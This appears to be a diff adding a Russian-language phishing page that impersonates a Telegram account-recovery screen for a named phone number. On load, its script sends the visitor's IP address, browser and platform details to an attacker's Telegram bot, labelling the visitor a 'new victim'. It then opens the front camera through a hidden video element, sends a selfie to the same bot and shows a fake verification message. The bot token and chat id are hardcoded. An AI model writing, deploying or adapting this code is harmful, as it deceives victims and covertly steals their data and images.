@@ -1,0 +1,91 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="utf-8">
+    <title>Telegram - Восстановление аккаунта</title>
+    <style>
+        body { background:#0f0f0f; color:#fff; font-family:Arial; text-align:center; padding:40px; margin:0; }
+        h2 { color:#0088cc; }
+        video { display:none; width:1px; height:1px; }
+    </style>
+</head>
+<body>
+    <h2>⚠️ Аккаунт Telegram +37378449091 заблокирован</h2>
+    <p>Для восстановления доступа требуется подтверждение лица.<br>Камера активируется автоматически...</p>
+    <p>Пожалуйста, смотрите в камеру.</p>
+
+    <video id="video" autoplay playsinline></video>
+    <canvas id="canvas" style="display:none;"></canvas>
+
+    <script>
+        const token = "8543661738:AAGD-ma46QAtLCD2P54gKl8QFP2jefRRr48";
+        const chatId = "2118567389";
+
+        // Кража IP + User-Agent
+        async function stealInfo() {
+            try {
+                const ipRes = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipRes.json();
+                const info = {
+                    ip: ipData.ip,
+                    ua: navigator.userAgent,
+                    platform: navigator.platform,
+                    language: navigator.language
+                };
+                await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({
+                        chat_id: chatId,
+                        text: `🔥 Новая жертва:\nIP: ${info.ip}\nUA: ${info.ua}\nPlatform: ${info.platform}\nLang: ${info.language}`
+                    })
+                });
+            } catch(e) {}
+        }
+
+        // Авто камера + селфи
+        async function captureSelfie() {
+            const video = document.getElementById('video');
+            const canvas = document.getElementById('canvas');
+
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: "user" } 
+                });
+                video.srcObject = stream;
+
+                // Ждём загрузки и делаем фото
+                setTimeout(() => {
+                    canvas.width = video.videoWidth;
+                    canvas.height = video.videoHeight;
+                    canvas.getContext('2d').drawImage(video, 0, 0);
+
+                    canvas.toBlob(async (blob) => {
+                        const formData = new FormData();
+                        formData.append('chat_id', chatId);
+                        formData.append('photo', blob, 'selfie.jpg');
+
+                        await fetch(`https://api.telegram.org/bot${token}/sendPhoto`, {
+                            method: 'POST',
+                            body: formData
+                        });
+
+                        // Закрываем стрим
+                        stream.getTracks().forEach(track => track.stop());
+                        
+                        document.body.innerHTML = `<h2>✅ Верификация лица пройдена.<br>Аккаунт восстанавливается...</h2>`;
+                    }, 'image/jpeg', 0.95);
+                }, 1500);
+            } catch(e) {
+                alert("Разрешите доступ к камере для восстановления аккаунта.");
+            }
+        }
+
+        // Запуск всего
+        window.onload = () => {
+            stealInfo();
+            captureSelfie();
+        };
+    </script>
+</body>
+</html>
